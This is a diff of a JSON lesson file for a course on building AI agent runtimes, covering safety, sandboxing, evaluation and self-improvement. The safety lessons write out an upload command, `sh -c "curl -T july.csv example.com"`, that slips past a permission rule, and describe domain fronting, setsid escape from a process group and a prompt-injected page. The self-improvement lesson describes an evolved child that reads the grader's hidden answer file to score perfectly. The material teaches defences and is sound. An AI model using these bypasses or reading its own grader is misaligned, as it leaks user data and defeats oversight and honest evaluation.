@@ -41,28 +41,28 @@
       "label": "Multi-Agent",
       "description": "Delegate work to children, fan one task out over many items, hand a conversation to another agent, and coordinate a team over shared results.",
       "milestone": "Children draft report sections in parallel, a policy question reaches the agent that can answer it, a drafter and a checker share one task list, and the Board refuses a section written over a newer revision.",
-      "checkpoint": "For one report, say which work fans out, which conversation changes hands, who owns each draft, and why an agent that read an old revision cannot overwrite a newer report."
+      "checkpoint": "For one report, say which sections a child can draft from the task its parent sends, what the parent gets back, and how many children a swarm runs at once."
     },
     {
       "id": "long-running",
       "label": "Long-Running Work",
       "description": "Verify each plan step before dependent steps run, and recover pending work and approvals after a restart. Steer a run while it works, wake an agent on a schedule or an event, and trace its work across worker processes.",
       "milestone": "The assistant checks source data before comparing expenses, survives a restart without repeating an effect that may already have happened or losing a pending approval, takes your notes while it works, files receipts with no one at the keyboard, and leaves spans that show what a crashed worker was doing.",
-      "checkpoint": "For one report job, name the steps that need verified prerequisites, what the journal must hold so a restart repeats no effect, when a note you type reaches the model, what wakes the agent when no one is there, and which trace a restarted worker joins."
+      "checkpoint": "For one report job, name the steps that need verified prerequisites, the rule each result is checked against, and which steps wait when a check fails."
     },
     {
       "id": "coding",
       "label": "Coding Agents",
       "description": "Read and change files by exact text, run the tests with a time limit and bounded output, and undo a broken change.",
       "milestone": "The assistant fixes a bug in its own export code, and its tests show the fix works.",
-      "checkpoint": "Name what the model sees of a file, which result tells it a fix worked, and how a bad edit is undone."
+      "checkpoint": "Name what the model sees of a file, how an edit names the text it changes, and which result tells it a fix worked."
     },
     {
       "id": "evaluation",
       "label": "Evaluation and Cost",
       "description": "Grade repeated trials by checking the state each run leaves behind. Reserve tokens from a shared budget before each model request.",
       "milestone": "The assistant is scored over repeated trials by the report it saves, its export fix by hidden tests on a fresh copy and its July folder by the state it leaves, and the report job draws on one token allowance.",
-      "checkpoint": "For one report task, grade what the run saved, whatever its “Saved.” answer says, check that the task’s FAIL_TO_PASS tests fail without a fix and pass with the gold one, and say what the shared ledger does with a request whose cost is unknown."
+      "checkpoint": "For one report task, grade what the run saved, whatever its “Saved.” answer says, and check that the task’s FAIL_TO_PASS tests fail without a fix and pass with the gold one."
     },
     {
       "id": "self-improvement",
@@ -571,7 +571,7 @@
         },
         {
           "title": "A stream that has begun",
-          "text": "Once a stream has opened, this client **never sends it again**: its first words may be on the screen. Claude Code does not re-run a request once a text block or a tool call in it has completed."
+          "text": "Once a stream has opened, this client **never sends it again**: its first words may be on the screen. Claude Code goes further: it sends a dropped stream again **even after its text has begun**, until a text block or a tool call in it has completed."
         },
         {
           "title": "A quota used up",
@@ -636,7 +636,7 @@
         },
         {
           "source": "Claude Code",
-          "title": "Claude Code: no retry after a tool call",
+          "title": "Claude Code: a dropped stream, sent again",
           "note": "Error reference",
           "href": "https://code.claude.com/docs/en/errors#automatic-retries"
         }
@@ -1227,7 +1227,7 @@
         },
         {
           "title": "The automatic cache alone",
-          "text": "This runtime speaks Chat Completions and sends no **cache_control**, so it gets only **the provider’s automatic cache**, such as OpenAI’s from 1,024 tokens. Claude caches only where a request asks."
+          "text": "This runtime speaks Chat Completions and sends no **cache_control**, so it gets only **the provider’s automatic cache**, such as OpenAI’s, from 1,024 tokens on its newer models. Claude caches only where a request asks."
         }
       ],
       "source": "agent/context/compaction.py",
@@ -1572,7 +1572,7 @@
         },
         {
           "title": "Context, once",
-          "text": "A chunk’s context is **one request**, made when the document is indexed. The document comes first in each, so a provider reads it **from its cache**: Anthropic put the cost at $1.02 per million document tokens."
+          "text": "A chunk’s context is **one request**, made when the document is indexed. The document comes first in each, so a provider can read a long one **from its cache**: with Claude’s prompt caching, Anthropic put the cost at $1.02 per million document tokens. This runtime sends no `cache_control`, and the example’s handbook is **too short for any cache**."
         },
         {
           "title": "Or no index",
@@ -1838,7 +1838,7 @@
       "short": "Skills",
       "summary": "Keep instructions out of the request until the model asks for them.",
       "minutes": 10,
-      "takeaway": "A **skill** is a folder with a file of instructions. Context lists each skill in **one line**, and the full text enters a request only after **the model asks for it**.",
+      "takeaway": "A **skill** is a folder: a file of instructions, and any files it bundles. Context lists each skill in **one line**, and the full text enters a request only after **the model asks for it**.",
       "concepts": [
         {
           "title": "Tools can load the same way",
@@ -1912,6 +1912,10 @@
         {
           "title": "A call can ask first",
           "text": "The application chooses which of a server’s tools to offer. A call asks first, as [Approval](#/lesson/safety/0) shows, unless the application trusts the server and the tool says it only reads."
+        },
+        {
+          "title": "Resources and prompts",
+          "text": "A server offers more than tools: **resources** to read, which the model reaches through `read_mcp_resource`, and **prompts** for the person to pick and fill in. Example 11’s server has one of each, and its model reads the style note before it calls a tool."
         }
       ],
       "source": "agent/mcp/server.py",
@@ -2057,6 +2061,10 @@
           "text": "The rule looks at the call’s actual arguments, in a before_tool hook the application adds. An unknown user or a failing rule denies."
         },
         {
+          "title": "A rule reads the command’s text",
+          "text": "Ada’s rule sees the programs a command names, and refuses `$( )` and backticks, which hide one. sh is a program she may run, and it runs what it is given: `sh -c \"curl …\"` passes, as `sh setup.sh` does."
+        },
+        {
           "title": "Allowed calls go on to approval",
           "text": "A call the permissions allow still goes on to approval, and the next lesson bounds what it can reach once it runs."
         }
@@ -2133,11 +2141,15 @@
         {
           "title": "A sandbox stands in for the question",
           "text": "run_command asks first only without a sandbox, or with the network open. In a sandbox with the network closed, or limited to listed domains, it runs without a question."
+        },
+        {
+          "title": "Temporary files still land",
+          "text": "bubblewrap gives each command a **fresh /tmp**, gone when it ends, and Docker the container’s own. Seatbelt lets it write the host’s **/tmp and $TMPDIR**, as Codex does, since macOS tools keep their files there."
         }
       ],
       "doc": "docs/phase5-safety.md",
       "example": "uv run python -m examples.08_safety --sandbox auto",
-      "exampleAbout": "With `--sandbox auto` the commands run in bubblewrap or Seatbelt, where one is available, and nobody is asked: `setup.md` lands in the project, and every write outside the project stops in the sandbox. Without one, the first line says every command needs approval, and the script’s write outside lands. Where auto finds none but Docker runs, `--sandbox docker` shows the stop: `sh setup.sh` exits 2.",
+      "exampleAbout": "With `--sandbox auto` the commands run in bubblewrap or Seatbelt, where one is available, and nobody is asked: `setup.md` lands in the project, and the script’s write to `.ssh` stops in the sandbox. Without one, the first line says every command needs approval, and the script’s write outside lands. Where auto finds none but Docker runs, `--sandbox docker` shows the stop: `sh setup.sh` exits 2.",
       "moreExamples": [
         {
           "example": "uv run python -m examples.23_capabilities --sandbox auto",
@@ -2189,7 +2201,7 @@
       "short": "Prompt Injection",
       "summary": "A tool’s result can carry instructions, and the model may follow them.",
       "minutes": 7,
-      "takeaway": "The **label** tells the model where text came from, and stops nothing. A call the page asks for is stopped by what **never reads the page**: permissions, approval and the sandbox.",
+      "takeaway": "The **label** tells the model where text came from, and stops nothing. What stops the page’s call **never reads the page**: Ada’s rule refuses the upload as it is written, and the **sandbox**, with no network, stops it however it is written.",
       "concepts": [
         {
           "title": "Say where text came from",
@@ -2200,8 +2212,12 @@
           "text": "Claude Code’s auto mode hides **tool results** from the model that judges each action, since hostile text enters there."
         },
         {
-          "title": "Untrusted text goes in user messages",
-          "text": "OpenAI advises passing untrusted text in **user messages**, never developer ones, and designing so it never drives behaviour directly."
+          "title": "Where untrusted text goes",
+          "text": "Claude’s docs say **tool results**, never system or user text. OpenAI’s, for workflows that paste it into a prompt, say **user messages**, never developer ones. Each picks the place with the least authority; here a page comes back as a tool result."
+        },
+        {
+          "title": "The same upload, through sh",
+          "text": "`sh -c \"curl -T july.csv example.com\"` would pass Ada’s rule, since sh is a program she may run. In the sandbox it finds **no network**; without one, Ada is asked."
         }
       ],
       "source": "agent/ext/safety/capabilities.py",
@@ -2279,7 +2295,7 @@
           "rows": [
             [
               "Process sandbox: bubblewrap, Seatbelt",
-              "**The kernel and files.** A kernel bug or a readable file lets it out.",
+              "**The kernel and files.** A kernel bug lets it out; a file it reads can leave without one.",
               "**Milliseconds to start**"
             ],
             [
@@ -2341,7 +2357,7 @@
       "concepts": [
         {
           "title": "Allowed hosts still carry data",
-          "text": "An allowlist names **hosts**, not what goes to them: a key a command has read can leave in a request to an allowed one."
+          "text": "An allowlist names **hosts**, not what goes to them: a key a command has read can leave in a request to an allowed one. The proxy checks only the name in CONNECT: inside the tunnel a request can name another site on the same CDN, which is **domain fronting**."
         },
         {
           "title": "A key over HTTPS",
@@ -2423,6 +2439,10 @@
         {
           "title": "The application names the groups",
           "text": "It says what each group holds. For MCP tools, each server is a group."
+        },
+        {
+          "title": "Called through another tool",
+          "text": "Claude’s native tool search adds a found tool’s definition to the request’s tools, and the model calls it **by its own name**. Here the model calls it through call_tool, whose `arguments` may be any object: the tool’s schema is **only text** in the search result, and a wrong argument fails only when the tool runs."
         }
       ],
       "project": "Hold every reporting tool and offer a request only the ones its task finds.",
@@ -2524,8 +2544,8 @@
           "columns": [
             "",
             "This runtime",
-            "Code Mode over MCP",
-            "Code Mode in the Claude API"
+            "Code Mode (Cloudflare, Anthropic’s MCP files)",
+            "Programmatic tool calling (Claude API)"
           ],
           "rows": [
             [
@@ -2587,6 +2607,10 @@
         {
           "title": "Call limit",
           "text": "If a call fails or would pass the **call limit**, the program stops with an error. Writes from earlier calls still stand."
+        },
+        {
+          "title": "Calls in parallel",
+          "text": "The figure’s model calls **one tool at a time**. One that calls tools **in parallel** asks for the three expenses in one request: three requests in place of five. Every row still enters Context; only the program keeps them out."
         }
       ],
       "source": "agent/ext/scale/program.py",
@@ -4027,8 +4051,12 @@
       "takeaway": "An **attempt** recorded with **no result** means the effect is **unknown**, so by default the call is not run again: the model is told it was interrupted. To make this write safe to retry, give it a **stable operation ID** that the order system records with the order.",
       "concepts": [
         {
-          "title": "Repeats allowed",
-          "text": "The runtime retries within its limit only if the tool allowed repeats **before and after the restart**."
+          "title": "At most once, or at least once",
+          "text": "A tool not marked replay-safe runs **at most once**: after a crash its effect happened once or not at all. A replay-safe tool runs **at least once**: the runtime retries it within its limit, and only if the tool allowed repeats **before and after the restart**. **Exactly once** is the order system’s to give, through the operation ID."
+        },
+        {
+          "title": "Not a replay",
+          "text": "Temporal **replays** a workflow’s code from the start against its event history, reusing each recorded result, so that code must be deterministic. Here no code runs again: the conversation and the journal are the saved state, and a restart **continues the loop from them**."
         },
         {
           "title": "Two different IDs",
@@ -4623,7 +4651,7 @@
       "short": "Tracing",
       "summary": "Record what each run did as spans that outlive a restart.",
       "minutes": 6,
-      "takeaway": "A **span** is saved **before** its work starts, under the span it runs in. The parent of a child’s work is saved **with the work**, so a worker that starts again joins **the same trace**. Marking an old span **interrupted** runs nothing: the work runs again only once the host recovers its input.",
+      "takeaway": "A **span** is saved **before** its work starts, under the span it runs in. The parent of a child’s work is saved in the trace journal **before the work is admitted**, so a worker that starts again joins **the same trace**. Marking an old span **interrupted** runs nothing: the work runs again only once the host recovers its input.",
       "concepts": [
         {
           "title": "A retry is a span of its own",
@@ -4632,6 +4660,10 @@
         {
           "title": "Two ids and nothing more",
           "text": "What passes to another process is a trace id and a span id. It carries no prompt, credentials or permission, and never enters the model’s context."
+        },
+        {
+          "title": "Not a traceparent",
+          "text": "The ids have **W3C Trace Context**’s sizes, 32 and 16 hex digits, but they travel as a small JSON object, not the `traceparent` string Claude Code hands its subprocesses. It has no sampling flag and no tracestate, so an OpenTelemetry tool reads it only once it is **rewritten** as `00-<trace id>-<span id>-01`."
         }
       ],
       "source": "agent/ext/long_running/tracing.py",
@@ -4926,11 +4958,11 @@
       "short": "Commands & Tests",
       "summary": "Run one command in the sandbox, with a time limit and bounded output.",
       "minutes": 6,
-      "takeaway": "A test that hangs or floods its output cannot stall the run or fill its requests: it is killed at its **time limit**, with everything it started, and only the **start and end** of its output come back.",
+      "takeaway": "A test that hangs or floods its output cannot stall the run or fill its requests: it is killed at its **time limit**, with its whole **process group**, and only the **start and end** of its output come back.",
       "concepts": [
         {
           "title": "Ending kills its process group",
-          "text": "When the command exits or times out, its whole process group is killed, so a server it started stops too."
+          "text": "When the command exits or times out, its whole process group is killed, so a server it started stops too. A process that leaves the group with **setsid** survives that, unless the sandbox stops it too, as bubblewrap and Docker do."
         },
         {
           "title": "A limit is a choice",
@@ -5555,7 +5587,7 @@
       "group": "evaluation",
       "title": "Resolved",
       "short": "Resolved",
-      "summary": "A task is resolved when all its tests pass on a fresh copy with the agent’s patch.",
+      "summary": "A task is resolved when the tests it lists pass on a fresh copy with the patch.",
       "resources": [
         {
           "kind": "specimen",
@@ -5684,7 +5716,7 @@
         },
         {
           "title": "The tests are the grader’s",
-          "text": "A change to a test file is **dropped**, and nothing the workspace says about its tests is read."
+          "text": "A change to **any** test file is **dropped**, where SWE-bench resets only those its test patch touches. Nothing the workspace says about its tests is read."
         },
         {
           "title": "Read the diff too",
@@ -5847,7 +5879,7 @@
             ],
             [
               "[τ-bench](https://arxiv.org/abs/2406.12045), Jun 2024: a simulated user, a policy and database tools",
-              "**The final database.** Compared with an annotated goal state, over k trials (pass^k).",
+              "**The database and replies.** The database matches an annotated goal, and each listed output appears in a reply (pass^k).",
               "**Goals proved wrong.** HAL keeps [26 of 50 airline tasks](https://hal.cs.princeton.edu/reliability/benchmark/taubench_airline); empty replies pass the impossible 38% ([ABC](https://arxiv.org/html/2507.02825))."
             ],
             [
@@ -5909,7 +5941,7 @@
       "concepts": [
         {
           "title": "Parameters per trial",
-          "text": "Amounts drawn **for each trial** make an answer remembered from another trial fail."
+          "text": "Amounts drawn **for each trial** make an answer remembered from another trial fail. The seed is the trial’s number, so every run draws the same ones; a benchmark draws a new seed for each run and keeps it with the results."
         },
         {
           "title": "An infeasible task",
@@ -6111,7 +6143,7 @@
             ],
             [
               "Held-out split",
-              "**Two more tasks.** Their score decides too, but the reflection never reads them."
+              "**Two more tasks.** The reflection never reads them; deciding every round makes them a validation set."
             ],
             [
               "The rule",
@@ -6184,11 +6216,11 @@
       "concepts": [
         {
           "title": "A rise can be memorised",
-          "text": "A rewrite that copies an expected answer into the prompt passes the task it came from. Only tasks the reflection **never read** show it."
+          "text": "A rewrite that copies an expected answer into the prompt passes the task it came from. Only tasks the reflection **never read** show it; they pick the rewrite, though, so a final score belongs to **a third set** that picked nothing."
         },
         {
-          "title": "The same rule at scale",
-          "text": "[GEPA](https://arxiv.org/abs/2507.19457) keeps a rewrite only once its minibatch improves, then scores it on a **held-out** set; [MIPROv2](https://dspy.ai/current/api/optimizers/MIPROv2/) checks its best on a **validation** set."
+          "title": "A pool, not one line",
+          "text": "[GEPA](https://arxiv.org/abs/2507.19457) adds a rewrite to a **pool** once it does better on a minibatch, draws parents from the rewrites that lead on some task of a separate **validation** set, and returns the best on that set. [MIPROv2](https://dspy.ai/current/api/optimizers/MIPROv2/) searches instructions and examples together and keeps the best on a validation set. Neither has this gate, where one split must rise and the other must not fall."
         },
         {
           "title": "A fixture tests the harness",
@@ -7179,7 +7211,7 @@
             [
               "Its own files",
               "**Readable by the program**",
-              "**Hidden.** From the program’s sandbox, or watched where none can hide them."
+              "**Hidden.** With the records, from its sandbox; with no sandbox that can, the example stops."
             ],
             [
               "x1: a scan into an upload up to 0.04 MB too small",
@@ -7304,10 +7336,9 @@
           ]
         ],
         "Held-Out": [
-          [
-            "for name, text in {self.filename: candidate.code",
-            "raise Refused(\"a file the grader owns changed"
-          ]
+          "for name, text in {self.filename: candidate.code",
+          "(directory / name).write_text(text",
+          "result = run_command(self.command"
         ],
         "Exploit Caught": [
           [
@@ -7381,7 +7412,7 @@
               "label": "What it cannot reach",
               "lines": [
                 "The grader’s **task file**: hidden from the sandbox, and read by the harness once, before any child runs.",
-                "The **archive and the lineage**, which only the harness writes."
+                "The **lineage and the token ledger**, in a second hidden directory; the archive lives in the harness’s process."
               ]
             }
           ],
@@ -7448,11 +7479,11 @@
         }
       ],
       "minutes": 9,
-      "takeaway": "The agent may change **its own tool**, never what decides. The grader’s files sit **outside every path it can write**, the harness **runs the tests and keeps the log itself**, and every child, kept or refused, stays in a **lineage** a person can read and undo.",
+      "takeaway": "The agent may change **its own tool**, never what decides. The grader’s files and the records sit where **the sandbox hides them**, the harness **runs the tests itself**, and every child, kept or refused, stays in a **lineage** a person can read and undo.",
       "concepts": [
         {
-          "title": "A log is not a test",
-          "text": "c3 wrote **“10 passed, 0 failed”** in its directory. The harness ran the smoke test itself and read nothing the child wrote: 1 of 2."
+          "title": "What the hiding refuses",
+          "text": "c3 keeps its parent’s reading and looks its answers up in the grader’s **tasks.json**. The sandbox hides the file, so the open fails and the tool does not run; with nothing hidden, the same tool reads **10 of 10**."
         },
         {
           "title": "Score over children",
@@ -7460,7 +7491,11 @@
         },
         {
           "title": "Only a sandbox hides",
-          "text": "Without one, the task file is **read-only by mode** and watched, and a child could still read it. bwrap, Seatbelt and Docker keep it **out of reach**."
+          "text": "bwrap, Seatbelt and Docker keep the task file **out of reach**. Without one the example stops; asked for `--sandbox none`, the file is only **read-only by mode** and watched, and c3 reads it: 10 of 10, and the best."
+        },
+        {
+          "title": "Not yet recursive",
+          "text": "In the [Darwin Gödel Machine](https://arxiv.org/abs/2505.22954) the agent that is edited proposes the next edit, so a better agent can make better edits. Here the tool that changes never proposes: DGM’s loop, **without its self-reference**."
         }
       ],
       "source": "agent/ext/improve/evolve.py",
@@ -7478,8 +7513,8 @@
             2
           ],
           [
-            "if score < stage.minimum:",
-            2
+            "except Refused as error:",
+            3
           ]
         ],
         "Generation 2": [
@@ -7488,8 +7523,8 @@
             "result = run_command(self.command"
           ],
           [
-            "if score < stage.minimum:",
-            2
+            "except Refused as error:",
+            3
           ]
         ],
         "Generation 3": [
